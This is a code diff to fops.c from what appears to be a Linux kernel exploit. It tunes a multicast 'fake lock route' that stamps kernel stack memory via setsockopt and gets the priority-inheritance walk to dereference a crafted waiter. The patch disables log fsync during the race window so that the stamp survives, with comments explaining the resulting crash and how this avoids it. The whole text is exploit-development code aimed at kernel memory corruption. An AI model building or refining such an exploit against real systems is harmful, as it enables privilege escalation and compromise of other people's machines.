@@ -1,0 +1,34 @@
+--- a/src/core/fops.c
++++ b/src/core/fops.c
+@@ -545,6 +545,15 @@
+   if (v > MCAST_RESTAMP_ROUNDS_MAX) v = MCAST_RESTAMP_ROUNDS_MAX;
+   return v;
+ }
++
++/* 0030: the payload log's fsync (0026) is a deep kernel path -- the very
++ * thing fops.c keeps warning about: "a deep syscall here rewrites the very
++ * stack words the stamp occupies".  The route prints its banner and fsyncs it
++ * BETWEEN the stamp and the walk, which is exactly the window in which the
++ * stamped waiter gets overwritten (the walk then reads waiter->lock == 0, the
++ * +0x1b0 crash).  So the fsync is switched off for that window and back on
++ * after the walk. */
++extern int g_log_sync;
+ 
+ void do_multicast_fake_lock_route(void) {
+   if (!page_base || !fake_lock || !fake_fops) {
+@@ -734,6 +743,7 @@
+     errno = 0;
+     int ret = setsockopt(fd, IPPROTO_IP, MCAST_BLOCK_SOURCE, stamp,
+                          (socklen_t)sizeof(stamp));
++    g_log_sync = 0;   /* 0030: no fsync between the stamp and the walk */
+     prev_ret = ret;
+     prev_errno = errno;
+     /* Publish the result through the out-of-band channel: printing it here
+@@ -831,6 +841,7 @@
+     int success = atomic_load(&consumer_success);
+     if (calls <= calls_before || success <= success_before) continue;
+     /* consumer fired: the PI walk derefed the crafted waiter and stored */
++    g_log_sync = 1;   /* 0030: the walk is done, the log may be flushed */
+     pr_info("mcast route won seq=%d walk#%d lock=%016zx\n", i, walk_id,
+             fake_lock);
+     route_ok = 1;
